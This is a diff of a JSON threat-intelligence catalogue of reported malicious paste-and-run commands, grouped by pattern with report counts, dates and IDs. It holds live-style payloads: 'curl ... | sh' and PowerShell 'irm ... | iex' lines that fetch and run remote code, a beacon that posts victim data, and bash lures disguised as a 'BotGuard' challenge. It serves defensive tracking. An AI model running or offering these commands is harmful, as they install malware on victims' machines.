@@ -128,12 +128,11 @@
   },
   {
     "Pattern": "curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && curl -fsSL \"<URL>\" | sh",
-    "DistinctPayloadCount": 7,
-    "ReportCount": 7,
-    "FirstSeen": "2026-12-02T02:52:02.217000+00:00",
+    "DistinctPayloadCount": 6,
+    "ReportCount": 6,
+    "FirstSeen": "2026-12-02T21:13:16.596000+00:00",
     "LastSeen": "2026-12-09T01:27:00.672000+00:00",
     "ReportIds": [
-      "cmx5j5e5v08pu0omlzg9fb402",
       "cmx6mhlgn0cfv0omlgwd7e9dq",
       "cmx7ab4zt0dw90omlxiisu51c",
       "cmxdl3yjz01do0omlmco09q7s",
@@ -147,63 +146,16 @@
       "curl -sL -d \"id=17431359-3461-49ce-91cf-3cdb65c25338&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fibor-jets[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-08T01%3A24%3A42.587Z&lastShellAt=2026-12-08T01%3A24%3A42.587Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
       "curl -sL -d \"id=7c587727-7bdf-4f5c-87ce-bb2c437306f1&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fbiometricsupport[.]in%2F&os=Linux%20x86_64&lastVisitAt=2026-12-02T21%3A13%3A04.101Z&lastShellAt=2026-12-02T21%3A13%3A04.101Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
       "curl -sL -d \"id=7f8088be-b124-462b-a607-f65d5e6fc55d&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fal-loaloah[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-09T01%3A26%3A45.796Z&lastShellAt=2026-12-09T01%3A26%3A45.796Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
-      "curl -sL -d \"id=ca59f090-638b-453f-961f-6251ed69abe6&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmasjidassyahid[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-08T08%3A01%3A41.231Z&lastShellAt=2026-12-08T08%3A01%3A41.231Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
-      "curl -sL -d \"id=f1cd234e-60d2-4835-be01-672fab55bfb6&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Ftimelesstilepro[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-02T02%3A51%3A45.031Z&lastShellAt=2026-12-02T02%3A51%3A45.031Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh"
+      "curl -sL -d \"id=ca59f090-638b-453f-961f-6251ed69abe6&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmasjidassyahid[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-08T08%3A01%3A41.231Z&lastShellAt=2026-12-08T08%3A01%3A41.231Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh"
     ]
   },
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 4,
-    "ReportCount": 76,
-    "FirstSeen": "2026-12-02T02:40:25.934000+00:00",
+    "ReportCount": 30,
+    "FirstSeen": "2026-12-02T03:02:29.586000+00:00",
     "LastSeen": "2026-12-08T20:52:24.317000+00:00",
     "ReportIds": [
-      "cmx5iqgx906y60omloc96h98t",
-      "cmx5irmg406zm0omlbydcy217",
-      "cmx5ismlv070q0omlim9mius1",
-      "cmx5isnt0070t0omlxz074f8u",
-      "cmx5itdyp073y0oml98861xrb",
-      "cmx5itjg4074n0omlsgru15lk",
-      "cmx5iucco07790omltbd85uy1",
-      "cmx5iude5077d0omlv4vnx4w3",
-      "cmx5iumba078y0omlejsa7ixh",
-      "cmx5iur7007bh0oml5ugjy1gs",
-      "cmx5iv8bm07cy0omlftl4pqim",
-      "cmx5ivcic07f30omltjcl75j1",
-      "cmx5ivesp07fa0omli1781o0z",
-      "cmx5ivj1c07hd0oml0mawe7bj",
-      "cmx5iwbbb07im0oml12vpfpxm",
-      "cmx5iwly207k20omlehpudib4",
-      "cmx5iwo7d07kd0omlmp9njgvr",
-      "cmx5iwo8g07ke0omlgt42lwu4",
-      "cmx5ixgia07pn0omlksompunn",
-      "cmx5ixh3907pt0omlxgfxekrw",
-      "cmx5ixmmo07rq0omlsi8ugbgq",
-      "cmx5ixmu707rr0omljxwel921",
-      "cmx5iy9fi07um0omlpt8vuuas",
-      "cmx5iyw6707vk0omlfpgluze8",
-      "cmx5iywaz07vl0omlxgahn9wr",
-      "cmx5iz5nc07yc0oml94ysabqd",
-      "cmx5izg25081n0omlrq640row",
-      "cmx5izvx408360oml364o8mvp",
-      "cmx5izyas083h0omltqvtt43n",
-      "cmx5j08s608530omlzbkcto50",
-      "cmx5j08zl08540omltxb59oa1",
-      "cmx5j1j6e08a90omleugc3di6",
-      "cmx5j1jhn08ab0oml8lp5o05i",
-      "cmx5j1n1n08e70oml2c07zimm",
-      "cmx5j2oq008ff0omlq9cn75id",
-      "cmx5j2y6408go0omlx96cqbaq",
-      "cmx5j2zni08gr0omlj68g13t6",
-      "cmx5j3wj408kh0oml7tfu8jeh",
-      "cmx5j43tq08lg0omljwz7sksd",
-      "cmx5j4d1c08mm0oml7zorva7t",
-      "cmx5j4rm308nl0omlhxqwq6i2",
-      "cmx5j531v08of0omlpuhd8brk",
-      "cmx5j592y08p20oml035xy80k",
-      "cmx5j5ov508s70oml7m99yh3j",
-      "cmx5j5tuc08sq0omlb22jqiyo",
-      "cmx5janm708vs0omllbwuacft",
       "cmx5jiu8x09870omlfih20nak",
       "cmx5jk58r099p0oml2ry2ta7q",
       "cmx5kay2q09o30oml03jdmxwh",
@@ -405,19 +357,6 @@
     ]
   },
   {
-    "Pattern": "(irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-02T02:55:57.262000+00:00",
-    "LastSeen": "2026-12-02T02:55:57.262000+00:00",
-    "ReportIds": [
-      "cmx5jafiz08ud0oml03h0a0bg"
-    ],
-    "PayloadExamples": [
-      "(irm 'https://cosmical2049[.]com/startapv2/f9b9bfb54f8b30ec' -UserAgent 'WUA/b1d0126493' -Headers @{'X-WUA'='b1d0126493'})|iex"
-    ]
-  },
-  {
     "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'hy09jzch.bulanimlek.fun/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
@@ -428,32 +367,6 @@
     ],
     "PayloadExamples": [
       "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'hy09jzch[.]bulanimlek[.]fun/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
-    ]
-  },
-  {
-    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'i5tpaofo.berzob.org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-02T02:50:56.702000+00:00",
-    "LastSeen": "2026-12-02T02:50:56.702000+00:00",
-    "ReportIds": [
-      "cmx5j3zlg08l10omlzosr30r3"
-    ],
-    "PayloadExamples": [
-      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'i5tpaofo[.]berzob[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
-    ]
-  },
-  {
-    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'kzlxnncu.berzob.org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-02T02:43:55.148000+00:00",
-    "LastSeen": "2026-12-02T02:43:55.148000+00:00",
-    "ReportIds": [
-      "cmx5iuybl07cf0omlevu5zw34"
-    ],
-    "PayloadExamples": [
-      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'kzlxnncu[.]berzob[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
     ]
   },
   {
